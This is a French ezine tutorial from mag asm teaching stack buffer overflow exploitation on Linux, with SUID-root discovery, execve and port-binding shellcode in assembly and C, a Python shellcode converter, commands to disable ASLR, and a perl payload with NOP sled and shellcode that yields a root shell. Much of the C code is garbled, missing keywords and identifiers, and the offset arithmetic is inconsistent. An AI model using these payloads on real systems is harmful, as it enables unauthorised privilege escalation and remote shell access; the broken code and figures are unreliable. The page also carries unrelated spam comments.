@@ -1,0 +1,594 @@
+mag_asm — Le Buffer OverflowArticle 8
+
+Le Buffer Overflow
+
+Article 8
+
+eZine lover (@eZine)
+Published in 
+mag asm
+ · 1 year ago
+ILLUSTRATION : CodingPY_big.png légende : hacking school
+
+CHAPEAU
+
+Les attaques par buffer overflow sont parmi les plus répandues, environ 60 % des attaques connues.
+
+Il s'agit d'exploiter un bug dans la gestion de zones mémoires déclarées dans le programme, afin de lui faire exécuter une action qu'il n'était pas censé faire.
+
+
+FIN CHAPEAU
+
+INTRODUCTION
+
+De manière générale, le pirate essaiera d'exécuter un bind de shell, une reverse connexion à distance ou un simple /bin/sh .
+
+Cela sera essayé sur un binaire ayant le SUID root, afin d'élever ses privilèges, jusqu'au statut de root.
+
+A la recherche du suid root
+
+La première chose à trouver sur une machine UNIX lors d'une attaque en local est un programme vulnérable, mais cela ne suffit pas.
+
+Il faudrait injecter notre code arbitraire dans un programme qui est exécuté avec les droits root même s'il est appelé par un utilisateur.
+
+Exemple:
+
+vous êtes utilisateur et vous voulez changer votre password, il faut pour cela que vous puissiez écrire dans /etc/shadow avec les droits root pour modifier le contenu.
+
+
+Si le pirate parvient à faire exécuter du code arbitraire au programme passwd (un /bin/sh par exemple) il se trouvera avec les droits root et sera en possession d'un shell qui lui permettra d'exécuter n'importe quelles commandes en tant que root.
+
+
+Comment savoir les programmes avec le suid root activé ?
+
+Il suffit de lancer la ligne de commande suivante : find / -type f -perm -04000
+
+ILLUSTRATION: bof1.jpg
+
+légende : trouver le suid root
+
+Explication générale sur le format ELF
+
+Un binaire n'est pas qu'une suite d'instructions assembleur qui s'appellent successivement, mais est composé d'un certains nombres d'autres éléments.
+
+D'abord une entête ELF (élément indispensable de tout exécutable sous ce format).
+
+Puis d'autres éléments tels que variables, code exécutable ...
+
+
+[entête ELF]
+
+contient toutes les informations nécessaires, telle que la localisation des autres structures du programme ainsi que leur localisation en mémoire...
+
+il est l'élément indispensable à tout programme ELF
+
+
+[Les segments ELF]
+
+Les différentes sections sont regroupées en segments.
+
+On retrouvera l'ensemble de ces entêtes (une pour chaque segment) dans la table des headers de segment, qui est elle même définie directement après le ELF header dans le fichier bin.
+
+
+[Les sections ELF]
+
+Les sections sont des zones qui seront chargées en mémoire lors de l'exécution du binaire.
+
+Chacune d'entre elles possède également un header qui est défini dans la table des headers de sections.
+
+
+On peut obtenir la localisation de chacune de ces sections ainsi que les informations grâce à deux outils objdump et readelf
+
+ILLUSTRATION: bof2.jpg
+
+légende : readelf
+
+
+Les sections les plus importantes sont:
+
+.ctors et .dtors : ces sections contiennent respectivement les adresses mémoires des fonctions qui doivent être appelées en début et en fin de programme. Ces sections sont propres au compilateur gcc
+.text : Cette section contient le code exécutable du programme
+.data : Cette section contient l'ensemble des variables globales du programme.
+.rodata : section dans laquelle sont définies les constantes
+.bss : contient les variables locales
+.got : chaque entrée de cette section contient entre autre l'adresse absolue des différentes fonctions, qu'elles soient appelées dynamiquement ou non. Cette table permet au programme d'avoir un accès directe aux différentes fonctions qu'il pourrait appeler.
+.plt : chaque section qui aura été préalablement appelée dans le programme sera référencée dans cette section. Chaque entrée permettra en autre de jumper sur l'adresse de la .got contenant l'adresse absolue de la fonction appelée.
+
+Compréhension des shellcodes
+
+Exemple 1
+
+
+La première chose à faire est donc de créer le programme assembleur.
+
+
+Prérequis:
+
+assembleur
+gdb
+bonne compréhension de la pile http://docs.cs.up.ac.za/programming/asm/derick_tut/syscalls.html
+Reprenons le programme assembleur de l'encadré, expliqué dans un article précédent.
+
+ENCADRE
+
+Xor eax,eax 
+xor ebx,ebx 
+xor ecx,ecx 
+xor edx,edx 
+jmp short string 
+code: 
+pop	ecx 
+mov bl,1 
+mov dl,23 
+mov al,4 
+int 0x80 
+dec bl 
+mov al,1 
+int 0x80 
+string : 
+call code 
+db 'bonjour, tout le monde!'
+
+FIN ENCADRE
+
+
+Nous voulons, pour pouvoir utiliser ce code pour une attaque de type buffer overflow, le transformer en code héxadecimal.
+
+Pour cela, j'utiliserai un programme que j'ai réalisé en python qui transforme directement le code en héxa, programme que je vous donne en encadré (shellcode.py). Pour une compréhension de ce programme, reportez vous au hacking school spécial python. Il faut que le programme en assembleur soit dans le même répertoire que shellcode.py
+
+
+ENCADRE : shellcode.py
+
+#!/usr/bin/env python 
+import os 
+
+file=raw_input("entrez le nom de votre programme en assembleur\n") 
+file1=file.split('.') 
+command="nasm "+file+" -o "+file1[0]+".o" 
+os.system(command) 
+command2="ndisasm -u "+file1[0]+".o >> shelltemp" 
+os.system(command2) 
+fd=open("shelltemp",'r') 
+ligne="".join(fd.readline()) 
+os.system("touch shellcode1") 
+fl=open("shellcode1",'w') 
+while ligne: 
+    tp=ligne.split(" ") 
+    fl.write(tp[2]) 
+    ligne="".join(fd.readline()) 
+fl.close() 
+fl=open("shellcode1",'r') 
+code=fl.read(2) 
+os.system("touch shellcode") 
+fc=open("shellcode",'w') 
+fc.write(r'shellcode[]="') 
+while code: 
+    hex=r"\x"+code 
+    fc.write(hex) 
+    code=fl.read(2) 
+fc.write(r'";') 
+fl.close() 
+fc.close() 
+os.system("rm shellcode1") 
+fd.close() 
+os.system("rm shelltemp")
+
+FIN ENCADRE
+
+ILLUSTRATION : bof3.jpg
+
+légende : shellcode
+
+Exemple 2 : execve()
+
+ENCADRE : Programme C:/bin/sh
+
+Int main(){ 
+	*command= ''//bin/sh ''; 
+	*args[2]; 
+	[0]=command; 
+	[1]=0; 
+	(command,args,0); 
+}
+
+FIN ENCADRE
+
+
+Pour écrire le programme en assembleur correspondant à celui en C dans l'encadré, nous allons devoir retourner sur le site des syscalls pour trouver comment écrire la fonction execve(): sys_execve(struct pt_regs regs) .
+
+
+On donne à cette fonction comme argument la chaîne de caractère suivie du caractère fin de chaîne soit //bin/sh.
+
+
+CDQ - Convert Double to Quad
+
+Syntaxe : CDQ
+
+CDQ etend a 64 bits le contenu signe de [EAX]. Le résultat est renvoyé dans [EDX:EAX].
+
+
+Nous mettons d'abord eax et edx à zéro.
+
+Ensuite nous créons la chaîne de caractère dans la pile en « pushant » eax comme la fin de chaîne et ensuite la chaîne //bin/sh .
+
+Nous sauvons le pointeur de la chaîne de caractère dans ebx.
+
+Avec cela le premier argument est rangé.
+
+Maintenant que nous avons le pointeur nous allons pourvoir créer un tableau dans lequel nous allons mettre eax (0, il sert à terminer le tableau), suivi du pointeur sur la chaîne de caractère .
+
+Nous pouvons maintenant charger le pointeur vers ce tableau dans ecx que nous pouvons utiliser comme deuxième argument de l'appel system.
+
+Tous les arguments sont prêts.
+
+Nous pouvons faire appel à la commande system execve (deux dernières lignes).
+
+
+ENCADRE:
+
+BITS 32 
+xor eax,eax 
+cdq 
+push eax 
+push long 0x68732f6e 
+push long 0x69622f2f 
+mov	  ebx,esp 
+push eax 
+push ebx 
+mov	  ecx,esp 
+mov  al,0x0b 
+int     0x80
+
+FIN ENCADRE
+
+
+Nous pouvons maintenant transformer le programme assembleur de l'encadré (appelé execve.asm).
+
+ILLUSTRATION: bof4.jpg
+
+légende: shellcode avec execve
+
+Exemple 3: Port Binding Shell
+
+cet exploit est souvent utilisé, il ouvre un port et exécute un shell quand quelqu'un se connecte au port.
+
+
+ENCADRE: programme en C du port binding shell
+
+#include<unistd.h> 
+#include<sys/socket.h> 
+#include<netinet/in.h> 
+
+int soc,cli; 
+struct sockaddr_in serv_addr; 
+int main(){ 
+	_addr.sin_family=2; 
+	_addr.sin_addr.s_addr=0; 
+	_addr.sin_port=0xAAAA; 
+	=socket(2,1,0); 
+	(soc,(struct sockaddr *)&serv_addr,0x10); 
+	(soc,1); 
+	=accept(soc,0,0); 
+	(cli,0); 
+	(cli,1); 
+	(cli,2); 
+	(''/bin/sh'',0,0); }
+
+FIN ENCADRE
+
+
+Nous utilisons toujours ici, execve(), la différence est que nous effectuons une connexion sur un port. Pour cela ,on crée un socket, on écoute et on accepte une connexion en lui offrant un /bin/sh.
+
+
+Cela nous donne un programme en assembleur qui ressemble à celui en encadré
+
+
+ENCADRE : port binding shell en assembleur
+
+BITS 32 
+xor eax,eax 
+xor ebx,ebx 
+cdq 
+push eax 
+push byte 0x1 
+push byte 0x2 
+mov ecx,esp 
+inc bl 
+mov al,102 
+int 0x80 
+mov esi,eax 
+push edx 
+push long 0xAAAA02AA 
+mov ecx,esp 
+push byte 0x10 
+push ecx 
+push esi 
+mov ecx,esp 
+inc bl 
+mov al,102 
+int 0x80 
+
+push  edx 
+push edx 
+push esi 
+mov ecx,esp 
+inc bl 
+mov al,102 
+int 0x80 
+mov ebx,eax 
+
+xor ecx,ecx 
+mov cl,3 
+loop: 
+dec cl 
+mov al,63 
+int 0x80 
+jnz loop 
+Push edx 
+push long 0x68732f2f 
+push long 0x6e69622f 
+mov ebx,esp 
+push edx 
+push ebx 
+mov ecx,esp 
+mov al,0x0b 
+int 0x80
+
+FIN ENCADRE
+
+Les stack overflow
+
+Les stack overflow sont les plus communes et les plus facilement exploitables.
+
+Prenons comme exemple ce programme:
+
+
+ENCADRE : Programme faillible utilisé
+
+int vuln(char *arg){ 
+	buffer[512]; 
+	i; 
+	(buffer,arg); 
+	1; 
+	} 
+int main(int argc, char **argv){ 
+	(argc<2)exit(0); 
+	(argv[1]; 
+	(1);}
+
+FIN ENCADRE
+
+
+Nous devons compiler le programme:
+
+gcc -o vuln1.c vuln1
+
+ensuite, nous devons désactiver le patch linux pour réussir cet exploit
+
+bash-3.00# cat /proc/sys/kernel/randomize_va_space 
+1 
+bash-3.00# echo 0 > /proc/sys/kernel/randomize_va_space 
+bash-3.00# 
+bash-3.00# cat /proc/sys/kernel/randomize_va_space 
+0 
+bash-3.00#
+
+Dans le programme ci dessus, le buffer a été déclaré avec une taille de buffer de 512 octets.
+
+
+Les sauvegardes des registres sur la pile sont codées sur 4 octets (registres 32 bits).
+
+Les deux arguments de la fonction func sont des adresses de buffer, ils sont codés sur 4 octets.
+
+
+Si nous arrivons à écrire 4 octets de plus que la taille du buffer, alors les 4 octets de EBP seront écrasés.
+
+
+Si nous arrivons à écrire 4 octets de plus, alors c'est EIP qui sera écrasé.
+
+
+Si EIP est écrasée par une valeur que nous aurons défini, lors de l'appel à ret, c'est la valeur modifiée qui sera pop dans la pile et sur laquelle le programme jumpera.
+
+
+On risque d'avoir un écart de 4 octets suivant la version du compilateur.
+
+
+Donnons le bit suid root à vuln1:
+
+chown root.root vuln1 
+chmod 4755 vuln1
+
+ILLUSTRATION: bof5.jpg
+
+légende : test de vulnérabilité avec 512 octets
+
+
+le test avec 512 octets de buffer ne nous donne pas satisfaction.
+
+Nous allons tenter avec 514 octets.
+
+ILLUSTRATION : bof6.jpg
+
+légende: test de vulnérabilité avec 514 octets
+
+
+Nous voyons qu'avec 514 octets, on commence à écraser eip (0x08004142)
+
+Par déduction, si nous essayons 516 octets, nous devrions arriver à 0x41424344 soit ABCD
+
+ILLUSTRATION: bof7.jpg
+
+légende : test de vulnérabilité avec 516 octets
+
+
+On obtient donc une erreur (segment fault) en essayant de jumper à l'adresse 0x41424344 qui est la représentation hexadécimale de DCBA.
+
+
+L'idée est donc de faire jumper le programme sur une suite d'instructions asm injectées en mémoire destinée à faire exécuter un /bin/sh.
+
+
+Le moyen le plus simple pour injecter un shellcode en mémoire est de le placer en argument du binaire vulnérable afin qu'il se trouve dans le buffer qui subira l'overflow.
+
+
+Afin que le programme exécute un code arbitraire, il est nécessaire d'écraser EIP avec l'adresse exacte en mémoire ou commence le shellcode.
+
+On va donc tester en ajouter des nop (ne rien faire (0x90)) jusqu'à ce que notre shellcode soit exécuté.
+
+ILLUSTRATION: bof8.jpg
+
+légende : La pile en détail
+
+
+Passons au calcul :
+
+pour écraser eip, nous avons du envoyer 518 A puis dcba = 522 octets.
+
+Donc pour arriver avant eip, il nous faut 518 octets.
+
+
+Nous allons donc faire :
+
+A x   154  + 340 NOP + 24 octets du shellcode + octets pour l'eip  = 522 octets
+
+Cela va donner : `perl -e 'print ''A'' x 156 . ''\x90'' x 340 . ''\x31\xC0\x99\x50\x68\x2F\x2F\x73\x68\x68\x2F\x62\x69\x6E\x89\xE3\x50\x53\x89\xE1\xB0\x0B\xCD\x80" . ''BBBB'' ' `
+
+ILLUSTRATION: bof9.jpg
+
+légende : lancement du bof
+
+
+Nous devons maintenant aller voir ce qu'il se passe dans eip.
+
+(gdb)x/2000xb $esp
+
+ILLUSTRATION: bof10.jpg
+
+légende : recherche des 0x90 Choisissons une adresse qui se trouve dans les nop:
+
+par exemple : 0xbfa412f0 Ala place de DCBA, on mettra donc \xf0\x12\xa4\xbf , n'oublions pas que l'intel travaille en little indian !
+
+`perl -e 'print ''A'' x 156 . ''\x90'' x 340  . '' \x31\xC0\x99\x50\x68\x2F\x2F\x73\x68\x68\x2F\x62\x69\x6E\x89\xE3\x50\x53\x89\xE1\xB0\x0B\xCD\x80" . ''\xf0\x12\xa4\xbf'' ' `
+
+On doit se retrouver avec un shell root alors que l'on a lancé le programme en utilisateur.
+
+ILLUSTRATION: bof11.jpg
+
+légende : On obtient un shell root
+
+
+Voilà nous avons obtenu un shell root.
+
+CONCLUSION
+
+Grâce à cet article, nous avons appris les bases d'un stack overflow. J'ai opté pour vous apprendre cela d'utiliser linux mais sachez que le principe est le même sous windows.
+
+Vous utiliserez bien sur pour cela comme compilateur devc++ par exemple et comme débugger Ollydbg que nous avons étudié dans un article précédent.
+
+
+ENCADRE
+
+ILLUSTRATION: livre2.jpg
+
+légende : http://www.syngress.com
+
+FIN ENCADRE
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Le Buffer Overflow
+mag asm
+@eZine • 1 year ago
+4x07 Implementasi Buffer Overflow
+omega
+@eZine • 1 year ago
+3x08: Escribiendo exploits basados en buffer overflow
+0ri0n Team Venezuela
+@eZine • 1 year ago
+Stack buffer overflow with syntax parsing?
+xbox
+@xbox • 2 years ago
+10 - IBOD/XIBOD 1.5.0 and prior Local Buffer Overflow Vulnerability
+Advisory
+@eZine • 4 years ago
+06 - flc <= 1.0.4 Local Stack Buffer Overflow Vulnerability
+Advisory
+@eZine • 4 years ago
+05 - glFTPd Local Stack Buffer Overflow Vulnerability, Linux/Unix-Compatible
+Advisory
+@eZine • 4 years ago
+02 - Stack Buffer Overflow on MPlayer v0.91 and previous, for Linux
+Advisory
+@eZine • 4 years ago
+Introduzione al Buffer Overflow
+guide hacker
+@DrWatson • 7 years ago
+Centronics Printer Port Buffer Atari ST
+atari
+@atari • 6 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 10 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 11 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
